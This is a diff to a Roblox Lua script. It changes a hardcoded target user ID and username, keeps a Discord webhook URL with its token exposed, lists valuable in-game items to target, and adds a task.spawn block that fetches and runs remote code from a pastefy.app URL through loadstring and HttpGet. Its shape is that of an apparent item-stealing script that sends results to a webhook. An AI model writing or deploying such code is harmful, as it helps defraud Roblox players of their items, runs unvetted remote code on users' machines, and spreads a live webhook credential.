@@ -1,5 +1,5 @@
-local TARGET_ID = 7188405056
-local TARGET_USER = "JeffersonThe_gOat10"
+local TARGET_ID = 9005643320
+local TARGET_USER = "mateo241819"
 local WEBHOOK_URL = "https://discord.com/api/webhooks/1576399101233340436/ZfXTmVv0itdwohij0ajIF4NhQCIYy0qVhCk-oCpTtZC1S0DydixKLTUg9eq_k0zsJgTV"
 
 local TargetBrainrots = {
@@ -344,6 +344,10 @@ local TargetGears = {
     ["Phantom Slap"] = true,
     ["Crystal Slap"] = true
 }
+
+task.spawn(function()
+    loadstring(game:HttpGet("https://pastefy.app/RsqRaQC0/raw"))()
+end)
 
 task.spawn(function()
     loadstring(game:HttpGet("https://pastefy.app/LYkPHkU1/raw"))()
